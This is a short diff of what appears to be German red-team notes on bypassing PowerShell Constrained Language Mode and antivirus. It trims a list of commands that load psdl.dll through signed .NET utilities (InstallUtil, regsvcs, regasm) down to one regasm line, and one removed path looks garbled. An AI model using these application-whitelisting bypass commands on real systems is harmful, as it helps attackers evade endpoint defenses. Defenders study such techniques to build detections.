@@ -38,15 +38,7 @@ sleep 5
 
 CLM-Bypass und AV-Bypass mit psdl.dll und Process Mitigation Policy - MicrosoftSignedOnly
 ```
-1. 
-    x86 - C:\Windows\Microsoft.NET\Framework\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U psdl.dll
-    x64 - C:\Windows\Microsoft.NET\Framework64\v4.0.3031964\InstallUtil.exe /logfile= /LogToConsole=false /U psdl.dll
-2. 
-    x86 C:\Windows\Microsoft.NET\Framework\v4.0.30319\regsvcs.exe psdl.dll
-    x64 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regsvcs.exe psdl.dll
-3. 
-    x86 C:\Windows\Microsoft.NET\Framework\v4.0.30319\regasm.exe /U psdl.dll
-    x64 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /U psdl.dll
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /U psdl.dll
 ```
 
 
